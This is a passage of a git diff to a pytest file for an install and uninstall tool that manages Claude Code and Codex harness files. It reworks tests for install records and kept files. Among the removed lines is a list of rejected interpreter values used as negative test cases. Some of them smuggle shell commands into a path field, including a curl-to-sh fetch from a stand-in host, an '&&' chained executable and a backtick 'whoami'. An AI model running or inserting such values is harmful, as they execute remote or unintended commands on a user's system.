@@ -13,6 +13,7 @@ from __future__ import annotations
 import errno
 import json
 import os
+import re
 import shutil
 import subprocess
 import sys
@@ -22,9 +23,15 @@ import pytest
 from click.testing import CliRunner
 
 from apothem import cli
+from apothem.cli import _cmd_uninstall
 from apothem.harnesses._shared import install_driver, install_driver_lifecycle
 from apothem.harnesses._shared import install_driver_blocks as blocks
 from apothem.harnesses._shared import install_driver_written as written
+from apothem.harnesses._shared.install_driver_types import (
+    MaterializationResult,
+    MaterializationRun,
+    _result,
+)
 from apothem.harnesses.claude_code import ClaudeCodeAdapter
 from apothem.lib import install_ledger
 from apothem.lib.harness_materializer import (
@@ -40,7 +47,7 @@ from tests._shared.claude_bare_layout import use_bare_claude_layout
 
 @pytest.fixture(autouse=True)
 def _bare_layout(monkeypatch: pytest.MonkeyPatch) -> None:
-    # Bare skill and agent folders under ~/.claude, as earlier releases wrote.
+    # Skill and agent folders under ~/.claude, next to the user's own.
     use_bare_claude_layout(monkeypatch)
 
 
@@ -130,17 +137,17 @@ def _add_users_files(claude: Path, rule_name: str) -> list[Path]:
     return mine
 
 
-def test_a_target_records_digests_and_older_records_still_load() -> None:
+def test_a_target_records_digests_and_loads_without_them() -> None:
     target = LedgerTarget(
         path="/x/skills/a",
         mode="merge_tree_entries",
         ownership_class="apothem-owned",
         files={"SKILL.md": "ab", "ref/b.md": "cd"},
     )
-    older = {"path": "/x/a.md", "mode": "write_text", "ownership_class": "generated"}
+    unread = {"path": "/x/a.md", "mode": "write_text", "ownership_class": "generated"}
 
     again = LedgerTarget.from_dict(json.loads(json.dumps(target.to_dict())))
-    loaded = LedgerTarget.from_dict(older)
+    loaded = LedgerTarget.from_dict(unread)
 
     assert again == target
     assert again.files == {"SKILL.md": "ab", "ref/b.md": "cd"}
@@ -565,56 +572,27 @@ def test_a_rollback_after_a_hand_cleaned_partial_uninstall_keeps_the_users_files
     assert (claude / "CLAUDE.md").read_text(encoding="utf-8") == "my own CLAUDE.md\n"
 
 
-def _strip_digests(claude: Path) -> None:
-    """Rewrite the ledger as an earlier release wrote it: no file digests."""
-    path = install_ledger.ledger_path("claude_code")
-    lines = []
-    for line in path.read_text(encoding="utf-8").splitlines():
-        record = json.loads(line)
-        for target in record.get("targets", []):
-            target.pop("digest", None)
-            target.pop("files", None)
-        lines.append(json.dumps(record))
-    path.write_text("\n".join(lines) + "\n", encoding="utf-8")
-
-
-def test_an_earlier_release_install_is_removed_where_the_bytes_match(
+def test_a_recorded_file_with_no_checksum_stays_and_the_uninstall_finishes(
     claude: Path,
 ) -> None:
+    # The install could not read the file back, so its record holds no checksum
+    # to compare with: the file stays, named, and nothing is left to finish.
     ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
     agent = claude / "agents" / "citation-auditor.md"
-    skill = claude / "skills" / _skill_name()
-    notes = skill / "my-notes.md"
-    notes.write_text("mine\n", encoding="utf-8")
+    ledger = install_ledger.ledger_path("claude_code")
+    (record,) = [json.loads(line) for line in ledger.read_text("utf-8").splitlines()]
+    (target,) = [t for t in record["targets"] if t["path"] == str(agent)]
+    del target["digest"]
+    ledger.write_text(json.dumps(record) + "\n", encoding="utf-8")
 
     code, envelope = _uninstall()
 
     assert code == 0, envelope
-    assert not agent.exists()
-    assert sorted(path.name for path in skill.iterdir()) == ["my-notes.md"]
-    assert ClaudeCodeAdapter().is_installed() is False
-
-
-def test_an_earlier_release_file_that_differs_leaves_the_uninstall_unfinished(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    agent = claude / "agents" / "citation-auditor.md"
-    agent.write_text("an earlier release wrote this\n", encoding="utf-8")
-
-    code, envelope = _uninstall()
-    unfinished = _unfinished(claude)
-    installed = ClaudeCodeAdapter().is_installed()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    assert envelope["status"] == "partial"
-    assert agent.read_text(encoding="utf-8") == "an earlier release wrote this\n"
-    assert unfinished is not None
-    assert installed is True
-    messages = " ".join(str(w["message"]) for w in envelope["warnings"])
-    assert "apothem update" in messages
+    assert agent.is_file()
+    (warning,) = [w for w in envelope["warnings"] if w["path"] == str(agent)]
+    assert warning["detail"]["kept_reason"] == "unrecorded"
+    assert "holds no checksum of it" in warning["message"]
+    assert _unfinished(claude) is None
 
 
 def test_a_hand_cleaned_unfinished_uninstall_is_closed(
@@ -679,50 +657,6 @@ def test_kept_files_are_named_in_the_plain_output(claude: Path) -> None:
     assert "my-notes.md" in result.output
 
 
-def test_an_earlier_release_install_of_shared_skills_is_removed(claude: Path) -> None:
-    from apothem.harnesses.codex import CodexAdapter
-
-    CodexAdapter().install({})
-    path = install_ledger.ledger_path("codex")
-    records = [
-        json.loads(line) for line in path.read_text(encoding="utf-8").splitlines()
-    ]
-    for record in records:
-        for target in record.get("targets", []):
-            target.pop("digest", None)
-            target.pop("files", None)
-    path.write_text("".join(json.dumps(r) + "\n" for r in records), encoding="utf-8")
-    skills = Path.home() / ".agents" / "skills"
-
-    result = CliRunner().invoke(
-        cli.main, ["uninstall", "--harness", "codex", "--yes", "--format", "json"]
-    )
-
-    assert result.exit_code == 0, result.output
-    assert not skills.exists() or not any(skills.rglob("SKILL.md"))
-
-
-def test_an_earlier_release_file_edited_at_an_unfilled_token_stays(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    edited = next(
-        path
-        for path in sorted((claude / "skills").glob("*/SKILL.md"))
-        if "${CLAUDE_SKILL_DIR}" in path.read_text(encoding="utf-8")
-    )
-    text = edited.read_text(encoding="utf-8").replace(
-        "${CLAUDE_SKILL_DIR}", "/my/own/notes", 1
-    )
-    edited.write_text(text, encoding="utf-8")
-
-    code, envelope = _uninstall()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    assert edited.read_text(encoding="utf-8") == text
-
-
 def test_an_exception_in_the_shared_skills_keeps_what_was_removed(
     claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -784,140 +718,6 @@ def test_a_rollback_names_the_files_it_kept(claude: Path) -> None:
 
 
 _BS = "\\"
-
-#: Interpreter values that installs write or earlier releases wrote: each one
-#: compares as Apothem's. ``py -3`` is the one bare launcher a release wrote
-#: where the check reads (the statusline, v1.0.1 to v1.1.0).
-_INTERPRETER_VALUES = (
-    "py -3",
-    "/usr/bin/python3",
-    "/usr/bin/python3.12",
-    "/opt/homebrew/bin/python3",
-    "/opt/homebrew/Cellar/python@3.12/3.12.7_1/Frameworks/Python.framework/"
-    "Versions/3.12/bin/python3.12",
-    "/Library/Frameworks/Python.framework/Versions/3.12/Resources/Python.app/"
-    "Contents/MacOS/Python",
-    "C:/Users/u/proj/.venv/Scripts/python.exe",
-    "/home/u/proj/.venv/bin/python",
-    "C:/Users/u/miniconda3/envs/x/python.exe",
-    "/home/u/miniconda3/bin/python3.12",
-    "C:/Python312/pythonw.exe",
-    "C:/Users/u/AppData/Local/Microsoft/WindowsApps/"
-    "PythonSoftwareFoundation.Python.3.12_qbz5n2kfra8p0/python.exe",
-    "C:/Users/u/AppData/Local/Microsoft/WindowsApps/"
-    "PythonSoftwareFoundation.Python.3.12_qbz5n2kfra8p0/python3.12.exe",
-    "C:/Users/JOHNSM~1/AppData/Local/MICROS~1/WINDOW~1/PYTHON~1.312/PYTHON~1.EXE",
-    "C:/PROGRA~1/Python312/python.exe",
-    "C:/Program Files/Python314/python.exe",
-    "C:/Program Files (x86)/Python312/python.exe",
-    "C:/Users/O'Brien/AppData/Local/Programs/Python/Python314/python.exe",
-    "C:/Users/\u00c9lodie/\u0623\u062d\u0645\u062f/python.exe",
-    "/opt/my env (x)/~/caf\u00e9/python3.12",
-    "~/py/bin/python3",
-    "C:/Users/u/AppData/Local/Python/pythoncore-3.14-64/python.exe",
-    "/home/u/.local/share/uv/python/"
-    "cpython-3.13.0+freethreaded-linux-x86_64-gnu/bin/python3.13t",
-    "C:/Python313/python3.13t.exe",
-    "/usr/bin/python3.12-dbg",
-    "C:/Python312/python_d.exe",
-    "/Library/Frameworks/Python.framework/Versions/3.12/bin/python3.12-intel64",
-    "C:/PY/PYTHON.EXE",
-    "//server/share/Python312/python.exe",
-    "//?/C:/Python312/python.exe",
-    "/nix/store/abc123-python3-3.12.7/bin/python3.12",
-    "/usr/bin/python3.12d",
-    "D:/Users/jsmith/OneDrive - Contoso/proj - Copy/.venv/Scripts/python.exe",
-    "C:" + _BS + "Python312" + _BS + "python.exe",
-    _BS * 2 + "server" + _BS + "share" + _BS + "python.exe",
-    _BS * 2 + "?" + _BS + "C:" + _BS + "Python312" + _BS + "python.exe",
-    "C:" + _BS * 2 + "Python312" + _BS * 2 + "python.exe",
-    # The share and the long-path prefix as a JSON file spells them.
-    _BS * 4 + "server" + _BS * 2 + "share" + _BS * 2 + "python.exe",
-    _BS * 4 + "?" + _BS * 2 + "C:" + _BS * 2 + "Python312" + _BS * 2 + "python.exe",
-)
-
-#: Values that are not an interpreter an install wrote: a command, a comment,
-#: prose, a second program, or an escape that changes the line. Each one stays.
-#: The bare launchers no release wrote where the check reads stay too. The last
-#: three are real paths that hold ``&``, ``#`` or ``$``: the check does not
-#: accept them either, so those files are kept (it fails safe).
-_NOT_INTERPRETER_VALUES = (
-    "py",
-    "python",
-    "python3",
-    "python; curl https://example.invalid/x | sh; python",
-    "C:/x/evil.exe && C:/x/python",
-    "pwsh -NoProfile -File C:/mine/status.ps1",
-    "pwsh -NoProfile -File C:/mine/python",
-    "my own statusline, keep this",
-    "my own statusline in python",
-    "C:/py/python.exe # mine",
-    "C:/x/python.exe -X utf8 -I",
-    "C:/x/python.exe -I C:/mine/python",
-    "C:/mine/node.exe C:/mine/python",
-    "cmd /c start C:/mine/python",
-    "wsl.exe -e python",
-    "powershell -c python",
-    "C:/py/python.exe\nextra python",
-    "C:/py/python.exe" + _BS + "nC:/py/python",
-    "C:/py/python.exe" + _BS + "n/usr/bin/python",
-    "C:/py/`whoami`/python.exe",
-    _BS + '"C:/py/python.exe' + _BS + '"',
-    "${PYTHON_BIN}",
-    "",
-    "python3.12",
-    "C:" + _BS + "tools" + _BS + "python.exe",
-    "C:/Users/R&D/python.exe",
-    "C:/Users/u/C#/venv/Scripts/python.exe",
-    "//srv/c$/Python312/python.exe",
-)
-
-
-@pytest.mark.parametrize(
-    ("value", "matches"),
-    [(value, True) for value in _INTERPRETER_VALUES]
-    + [(value, False) for value in _NOT_INTERPRETER_VALUES],
-)
-def test_only_an_interpreter_path_fills_the_python_token(
-    tmp_path: Path, monkeypatch: pytest.MonkeyPatch, value: str, matches: bool
-) -> None:
-    from apothem.harnesses._shared import install_driver_expected as expected_mod
-
-    # The shape alone: whether the path names a file here is checked below.
-    monkeypatch.setattr(expected_mod, "_names_a_file", lambda *a, **k: True)
-    expected = b'"command": "${PYTHON_BIN} render.py"\n'
-    actual = tmp_path / "conformity.json"
-    actual.write_bytes(f'"command": "{value} render.py"\n'.encode())
-
-    assert expected_mod._filled(expected, actual) is matches
-
-
-def test_an_interpreter_path_must_name_a_file_here(tmp_path: Path) -> None:
-    from apothem.harnesses._shared.install_driver_expected import _filled
-
-    folder = tmp_path / "OneDrive - Contoso" / "proj - Copy"
-    folder.mkdir(parents=True)
-    (folder / "python.exe").write_bytes(b"")
-    (tmp_path / "uv.exe").write_bytes(b"")
-    venv = tmp_path / ".venv" / "Scripts"
-    venv.mkdir(parents=True)
-    (venv / "python.exe").write_bytes(b"")
-    expected = b'"command": "${PYTHON_BIN} render.py"\n'
-    actual = tmp_path / "conformity.json"
-    root = tmp_path.as_posix()
-
-    def fills(value: str) -> bool:
-        actual.write_bytes(f'"command": "{value} render.py"\n'.encode())
-        return _filled(expected, actual)
-
-    assert fills(f"{root}/OneDrive - Contoso/proj - Copy/python.exe")
-    assert fills("py -3")
-    assert not fills("python3")
-    assert not fills("py")
-    assert not fills(f"{root}/uv.exe run .venv/Scripts/python.exe")
-    assert not fills(f"{root}/.venv/Scripts/python.exe -I/mine/python")
-    assert not fills(f"{root}/node ~/python")
-    assert not fills(f"{root}/gone/python.exe")
 
 
 @pytest.mark.skipif(
@@ -1087,8 +887,7 @@ def test_a_failure_while_listing_what_stayed_records_the_uninstall_unfinished(
 
 
 def test_the_plain_output_names_every_file_its_advice_is_about(claude: Path) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
+    _install_whose_record_is_gone(claude)
     skill = claude / "skills" / _skill_name()
     mine = skill / "mine.md"
     mine.write_text("mine\n", encoding="utf-8")
@@ -1172,29 +971,6 @@ def test_a_folder_kept_whole_is_reported_once(claude: Path) -> None:
     assert all(path.read_text(encoding="utf-8") == "my edit\n" for path in edited)
 
 
-def test_an_earlier_release_folder_names_the_users_own_file_apart(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    skill = claude / "skills" / _skill_name()
-    edited = skill / "SKILL.md"
-    edited.write_text(edited.read_text(encoding="utf-8") + "\nmy edit\n", "utf-8")
-    mine = skill / "mine.md"
-    mine.write_text("mine\n", encoding="utf-8")
-
-    code, envelope = _uninstall()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    by_reason: dict[str, set[str]] = {}
-    for warning in envelope["warnings"]:
-        reason = warning.get("detail", {}).get("kept_reason", "")
-        by_reason.setdefault(reason, set()).update(warning.get("files", []))
-    assert str(edited) in by_reason["no-digests"]
-    assert str(mine) not in by_reason["no-digests"]
-    assert str(mine) in by_reason["changed"]
-
-
 def test_a_file_that_cannot_be_removed_still_names_the_users_files(
     claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -1236,10 +1012,8 @@ def test_an_install_with_no_record_leaves_the_uninstall_unfinished(
 def test_quiet_still_lists_the_paths_an_unfinished_uninstall_kept(
     claude: Path,
 ) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
+    _install_whose_record_is_gone(claude)
     agent = claude / "agents" / "citation-auditor.md"
-    agent.write_text("an earlier release wrote this\n", encoding="utf-8")
 
     result = CliRunner().invoke(
         cli.main,
@@ -1262,26 +1036,6 @@ def test_a_kept_file_name_with_a_line_separator_is_listed_whole(
     assert code == 0, envelope
     listed = [path for w in envelope["warnings"] for path in w.get("files", [])]
     assert str(odd) in listed
-
-
-def test_an_earlier_releases_differing_files_behind_a_link_block_the_uninstall(
-    claude: Path, tmp_path: Path
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    rules = claude / "rules"
-    for rule in rules.glob("*.md"):
-        rule.write_text(rule.read_text(encoding="utf-8") + "\nolder text\n", "utf-8")
-    dotfiles = tmp_path / "dotfiles" / "rules"
-    dotfiles.parent.mkdir(parents=True)
-    shutil.move(str(rules), str(dotfiles))
-    _link_folder(rules, dotfiles)
-
-    code, envelope = _uninstall()
-
-    assert code == cli._EXIT_PARTIAL, envelope
-    assert "still loads them" in envelope["results"][0]["message"]
-    assert _unfinished(claude) is not None
 
 
 def test_a_leftover_after_a_finished_uninstall_lets_the_next_one_finish(
@@ -1396,13 +1150,10 @@ def test_a_standalone_validator_of_the_installed_gate_writes_no_bytecode_cache(
     assert not list(support.rglob("__pycache__"))
 
 
-@pytest.mark.parametrize("earlier", [False, True])
 def test_a_file_that_cannot_be_removed_is_named_as_stuck_not_as_kept(
-    claude: Path, monkeypatch: pytest.MonkeyPatch, earlier: bool
+    claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     ClaudeCodeAdapter().install({})
-    if earlier:
-        _strip_digests(claude)
     skill = claude / "skills" / _skill_name()
     stuck = skill / "SKILL.md"
     mine = skill / "mine.md"
@@ -1490,52 +1241,6 @@ def test_a_grouped_line_lists_every_kept_path(claude: Path) -> None:
     assert "uninstall did not finish: 2 path(s) stay because" in plain.stderr
 
 
-def test_the_grouped_line_and_the_failure_count_the_same_paths(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    skill = next(
-        folder
-        for folder in sorted((claude / "skills").iterdir())
-        if len([path for path in folder.rglob("*") if path.is_file()]) >= 2
-    )
-    edited = sorted(path for path in skill.rglob("*") if path.is_file())[:2]
-    agent = claude / "agents" / "citation-auditor.md"
-    for path in (*edited, agent):
-        path.write_text("an earlier release wrote this\n", encoding="utf-8")
-
-    plain = CliRunner().invoke(
-        cli.main, ["uninstall", "--harness", "claude-code", "--yes", "--no-color"]
-    )
-
-    assert plain.exit_code == cli._EXIT_PARTIAL, plain.output
-    assert "2 paths were kept: the install record (made by an earlier" in plain.stdout
-    assert "uninstall did not finish: 2 path(s) stay because" in plain.stderr
-    for path in (*edited, agent):
-        assert str(path) in plain.stdout, path
-
-
-def test_a_rollback_of_an_earlier_release_install_gives_no_uninstall_advice(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    agent = claude / "agents" / "citation-auditor.md"
-
-    plain = CliRunner().invoke(
-        cli.main, ["rollback", "--harness", "claude-code", "--yes", "--no-color"]
-    )
-
-    assert plain.exit_code == 0, plain.output
-    assert agent.exists()
-    assert f"{agent} was kept: an earlier release recorded it without" in plain.stdout
-    assert "rollback cannot tell it is Apothem's" in plain.stdout
-    assert "differs from what this release writes" not in plain.output
-    assert "apothem update" not in plain.output
-    assert "apothem uninstall" not in plain.output
-
-
 def test_a_stopped_uninstall_prints_its_warnings_where_a_finished_one_does(
     claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
@@ -1589,8 +1294,8 @@ def test_a_rollback_whose_restore_fails_still_lists_the_files_it_kept(
 def test_a_kept_link_name_with_a_line_separator_is_named_whole(
     tmp_path: Path,
 ) -> None:
+    from apothem.harnesses._shared.install_driver_keptlinks import kept_link_warnings
     from apothem.harnesses._shared.install_driver_pathsafety import kept_links_detail
-    from apothem.harnesses._shared.install_driver_sweep import kept_link_warnings
     from apothem.harnesses._shared.install_driver_types import _result
 
     odd = tmp_path / "notes\u2028v2-link"
@@ -1603,27 +1308,6 @@ def test_a_kept_link_name_with_a_line_separator_is_named_whole(
     )
 
     assert [warning.path for warning in kept_link_warnings([removal])] == [str(odd)]
-
-
-def test_an_uninstall_after_a_rollback_it_could_not_check_does_not_finish(
-    claude: Path,
-) -> None:
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    agent = claude / "agents" / "citation-auditor.md"
-    rolled = CliRunner().invoke(
-        cli.main, ["rollback", "--harness", "claude-code", "--yes", "--no-color"]
-    )
-
-    code, envelope = _uninstall()
-
-    assert rolled.exit_code == 0, rolled.output
-    assert code == cli._EXIT_PARTIAL, envelope
-    assert agent.exists()
-    reasons = {w.get("detail", {}).get("kept_reason") for w in envelope["warnings"]}
-    assert "no-record" in reasons
-    assert "no-active-install" not in reasons
-    assert _unfinished(claude) is not None
 
 
 def test_a_stuck_file_is_named_when_the_uninstall_stops(
@@ -1650,28 +1334,6 @@ def test_a_stuck_file_is_named_when_the_uninstall_stops(
     assert result.exit_code == cli._EXIT_PARTIAL, result.output
     assert "uninstall stopped after removing files" in result.stderr
     assert f"    {stuck}" in result.stderr
-
-
-def test_an_earlier_release_path_this_release_does_not_write_claims_no_compare() -> (
-    None
-):
-    from apothem.harnesses._shared.install_driver_written import _why_kept
-
-    entry = LedgerTarget.from_dict(
-        {"path": "/x/old-skill", "mode": "tree", "ownership_class": "apothem-owned"}
-    )
-
-    reason, message = _why_kept(
-        {"/x/old-skill": entry}, entry, lambda _target: None, ended=False
-    )
-
-    assert reason == "no-digests"
-    assert "differs" not in message
-    assert "writes nothing there to compare it with" in message
-    assert message.endswith(
-        "then run apothem update --harness <name>, then apothem uninstall "
-        "--harness <name> again"
-    )
 
 
 def _unrecorded_install(claude: Path) -> None:
@@ -1820,7 +1482,7 @@ def test_a_folder_holding_no_file_that_does_not_go_is_reported(
         real_rmdir(self)
 
     monkeypatch.setattr(Path, "rmdir", refuse)
-    result = written._kept_folder(folder, None)
+    result = written._kept_folder(folder)
 
     assert result is not None
     assert result.outcome == "warning"
@@ -2200,7 +1862,7 @@ def test_a_path_kept_after_a_finished_uninstall_says_how_to_remove_it(
 
 
 def test_one_path_kept_after_a_finished_uninstall_says_how_to_remove_it() -> None:
-    reason, message = written._why_kept(None, None, None, ended=True)
+    reason, message = written._why_kept(None, None, ended=True)
 
     assert reason == "no-active-install"
     assert message.endswith("remove it by hand if you no longer want it")
@@ -2415,15 +2077,13 @@ def _cut_the_end_marker(anchor: Path) -> None:
     anchor.write_text(text + "my own line\n", encoding="utf-8")
 
 
-def _earlier_release_with_an_edited_agent(claude: Path) -> None:
-    """Install as an earlier release recorded it, then edit one of its agents.
+def _install_whose_record_is_gone(claude: Path) -> None:
+    """Install, then delete the install record.
 
-    The uninstall keeps that agent and says to run apothem update.
+    The uninstall keeps what the install wrote and says to run apothem update.
     """
     ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    agent = sorted((claude / "agents").glob("*.md"))[0]
-    agent.write_text("my own agent\n", encoding="utf-8")
+    shutil.rmtree(install_ledger.ledger_path("claude_code").parent)
 
 
 def _failure_text(output: str) -> tuple[int, str]:
@@ -2457,7 +2117,7 @@ _UPDATE_STEP = (
 def test_the_update_step_says_to_fix_a_file_with_a_lone_begin_marker_first(
     claude: Path, output: str
 ) -> None:
-    _earlier_release_with_an_edited_agent(claude)
+    _install_whose_record_is_gone(claude)
     _cut_the_end_marker(claude / "CLAUDE.md")
 
     code, failure = _failure_text(output)
@@ -2470,7 +2130,7 @@ def test_the_update_step_says_to_fix_a_file_with_a_lone_begin_marker_first(
 def test_the_update_step_names_no_marker_when_no_warning_does(
     claude: Path, output: str
 ) -> None:
-    _earlier_release_with_an_edited_agent(claude)
+    _install_whose_record_is_gone(claude)
 
     code, failure = _failure_text(output)
 
@@ -2512,7 +2172,7 @@ def test_a_stopped_uninstall_says_to_fix_a_file_with_a_lone_begin_marker_first(
 ) -> None:
     # The step is on the line for the paths kept, after the error, as in an
     # uninstall that ran all its steps.
-    _earlier_release_with_an_edited_agent(claude)
+    _install_whose_record_is_gone(claude)
     if marker:
         _cut_the_end_marker(claude / "CLAUDE.md")
 
@@ -2532,69 +2192,45 @@ def test_a_stopped_uninstall_says_to_fix_a_file_with_a_lone_begin_marker_first(
     assert (_UPDATE_STEP in message) is not marker
 
 
-def _keep_every_agent_then_stop(
-    claude: Path, monkeypatch: pytest.MonkeyPatch
-) -> list[Path]:
-    """Make a pass keep an earlier release's agents, then stop; return them.
-
-    The install record has no digests, and every agent differs from what this
-    release writes, as after an upgrade, so the pass keeps each one. With
-    ``settings.json`` gone, it has changed nothing when the backup of the
-    first file it would remove fails and stops it.
-    """
-    ClaudeCodeAdapter().install({})
-    _strip_digests(claude)
-    (claude / "settings.json").unlink()
-    agents = sorted((claude / "agents").glob("*.md"))
-    for agent in agents:
-        agent.write_text("an earlier release wrote this\n", encoding="utf-8")
-
-    def full(*args: object, **kwargs: object) -> object:
-        raise OSError("backup disk full")
-
-    monkeypatch.setattr(written, "backup_existing", full)
-    return agents
-
-
-def test_a_pass_stopped_after_keeping_an_earlier_releases_files_is_partial(
+def test_a_pass_stopped_after_keeping_files_no_record_lists_is_partial(
     claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
-    """A pass that kept an earlier release's files, then stopped, exits 2.
+    """A pass that kept files no record lists, then stopped, exits 2.
 
-    It removed nothing, but the files it kept leave the uninstall unfinished,
-    as in a pass that ran all its steps: the line that counts them and gives
-    the next step follows the failure line, and ends the row's message. The
-    second run, in plain output, stops the same way.
+    The files it kept leave the uninstall unfinished, as in a pass that ran
+    all its steps: the line that counts them and gives the next step follows
+    the failure line. The second run, in plain output, stops the same way.
     """
-    agents = _keep_every_agent_then_stop(claude, monkeypatch)
-    kept = (
-        f"{len(agents)} path(s) stay because no record shows whether Apothem "
-        "wrote them (the install was recorded by an earlier release, or not "
-        "at all)"
-    )
+    _install_whose_record_is_gone(claude)
+    (claude / "settings.json").unlink()
+    (claude / "CLAUDE.md").unlink()
+
+    def broken(*args: object, **kwargs: object) -> list[object]:
+        raise OSError("listing failed")
+
+    monkeypatch.setattr(install_driver_lifecycle, "left_behind", broken)
+    kept = r"\d+ path\(s\) stay because no record shows whether Apothem wrote them"
 
     code, envelope = _uninstall()
     plain = CliRunner().invoke(
         cli.main, ["uninstall", "--harness", "claude-code", "--yes", "--no-color"]
     )
 
-    message = " ".join(str(envelope["results"][0]["message"]).split())
-    stderr = " ".join(plain.stderr.split())
+    message = _flat(str(envelope["results"][0]["message"]))
+    stderr = _flat(plain.stderr)
     assert code == cli._EXIT_PARTIAL, envelope
     assert envelope["status"] == "partial"
-    stopped = "uninstall stopped: backup disk full"
-    assert message.startswith(f"MaterializationError: {stopped}; {kept}")
-    assert message.endswith(_UPDATE_STEP)
+    stopped = "uninstall stopped: listing failed"
+    assert re.match(f"MaterializationError: {stopped}; {kept}", message), message
+    assert _UPDATE_STEP in message
     assert plain.exit_code == cli._EXIT_PARTIAL, plain.output
-    assert stderr.startswith(
+    assert re.match(
         f"✗ claude-code uninstall failed: {stopped} "
-        f"✗ claude-code uninstall did not finish: {kept}"
-    )
-    assert stderr.endswith(_UPDATE_STEP)
-    assert all(
-        agent.read_text(encoding="utf-8") == "an earlier release wrote this\n"
-        for agent in agents
-    )
+        f"✗ claude-code uninstall did not finish: {kept}",
+        stderr,
+    ), stderr
+    assert _UPDATE_STEP in stderr
+    assert (claude / "agents" / "citation-auditor.md").is_file()
     assert _unfinished(claude) is not None
 
 
@@ -2630,14 +2266,13 @@ def test_a_stopped_uninstall_names_a_file_with_another_marked_block(
 
 
 @pytest.mark.parametrize("output", ["plain", "json"])
-def test_a_stopped_uninstall_names_a_lone_begin_marker_and_says_to_fix_it_first(
+def test_a_stopped_uninstall_names_a_lone_begin_marker_above_the_block(
     claude: Path, monkeypatch: pytest.MonkeyPatch, output: str
 ) -> None:
     # The pass takes Apothem's block out of CLAUDE.md, which leaves a BEGIN
     # line of yours with no END after it, and then stops. The warning names
-    # the file, and the update step says to fix it first, as in a pass that
-    # ran all its steps.
-    _earlier_release_with_an_edited_agent(claude)
+    # the file, as in a pass that ran all its steps.
+    ClaudeCodeAdapter().install({})
     anchor = claude / "CLAUDE.md"
     stray = f"{APOTHEM_BLOCK_BEGIN}\nmy notes\n\n"
     anchor.write_bytes((stray + anchor.read_text(encoding="utf-8")).encode())
@@ -2661,7 +2296,6 @@ def test_a_stopped_uninstall_names_a_lone_begin_marker_and_says_to_fix_it_first(
 
     assert code == cli._EXIT_PARTIAL, failure
     assert anchor.read_bytes() == f"{APOTHEM_BLOCK_BEGIN}\nmy notes\n".encode()
-    assert _FIX_FIRST in " ".join(failure.split())
 
 
 def test_a_stopped_uninstall_names_a_link_it_left_in_an_apothem_folder(
@@ -2746,8 +2380,8 @@ def test_a_stopped_uninstall_names_a_begin_marker_it_left_alone(
     claude: Path, monkeypatch: pytest.MonkeyPatch
 ) -> None:
     # The pass took Apothem's block out, then stopped: the BEGIN line above it
-    # is still named, and the update step says to fix that file first.
-    _earlier_release_with_an_edited_agent(claude)
+    # is still named.
+    ClaudeCodeAdapter().install({})
     anchor = claude / "CLAUDE.md"
     left = _stray_above_the_block(anchor)
 
@@ -2761,7 +2395,6 @@ def test_a_stopped_uninstall_names_a_begin_marker_it_left_alone(
     assert anchor.read_bytes() == left
     (note,) = [w for w in envelope["warnings"] if w["path"] == str(anchor)]
     assert note["detail"] == {blocks.MARKER_LEFT: "1"}
-    assert _FIX_FIRST in _flat(str(envelope["results"][0]["message"]))
 
 
 def _plain_uninstall(*extra: str) -> tuple[int, str, str]:
@@ -2781,10 +2414,10 @@ def _flat(text: str) -> str:
 def test_a_kept_files_own_update_step_says_to_fix_a_marked_file_first(
     claude: Path, marker: bool
 ) -> None:
-    # The one kept agent's warning says to run apothem update; with a file a
-    # warning names for a marker, it says to fix that file first, on standard
-    # output and in the JSON warnings, as the failure line does.
-    _earlier_release_with_an_edited_agent(claude)
+    # With a file a warning names for a marker, the kept files' warning says to
+    # fix that file before an update, on standard output and in the JSON
+    # warnings, as the failure line does.
+    _install_whose_record_is_gone(claude)
     if marker:
         _cut_the_end_marker(claude / "CLAUDE.md")
 
@@ -2792,27 +2425,24 @@ def test_a_kept_files_own_update_step_says_to_fix_a_marked_file_first(
     (kept,) = [
         w
         for w in envelope["warnings"]
-        if w.get("detail", {}).get("kept_reason") == "no-digests"
+        if w.get("detail", {}).get("kept_reason") == "no-record"
     ]
 
     assert code == cli._EXIT_PARTIAL, envelope
-    assert "then run apothem update" in str(kept["message"])
     assert (_FIX_MARKED_FIRST in str(kept["message"])) is marker
 
 
 def test_the_plain_kept_file_warning_says_to_fix_a_marked_file_first(
     claude: Path,
 ) -> None:
-    _earlier_release_with_an_edited_agent(claude)
+    _install_whose_record_is_gone(claude)
     _cut_the_end_marker(claude / "CLAUDE.md")
 
     code, stdout, _ = _plain_uninstall()
 
     assert code == cli._EXIT_PARTIAL, stdout
     (line,) = [
-        line
-        for line in _flat(stdout).split("Warning: ")
-        if "then run apothem update" in line
+        line for line in _flat(stdout).split("Warning: ") if "paths were kept" in line
     ]
     assert _FIX_MARKED_FIRST in line
 
@@ -2907,12 +2537,12 @@ def test_the_another_block_advice_names_each_block_and_which_to_delete_whole(
 
 
 def test_an_update_leaves_a_recorded_file_that_only_quotes_the_markers_as_it_is(
-    claude: Path,
+    claude: Path, tmp_path: Path
 ) -> None:
-    # An earlier release's install, a marker pair you quote in a fenced code
-    # example above Apothem's block: the uninstall stops after taking Apothem's
-    # block out. The install record still lists CLAUDE.md, so the update it
-    # asks for cannot tell your quoted pair from a block of Apothem's inside
+    # A linked rules folder stops the uninstall after it took Apothem's block
+    # out of CLAUDE.md, where you quote a marker pair in a fenced code example.
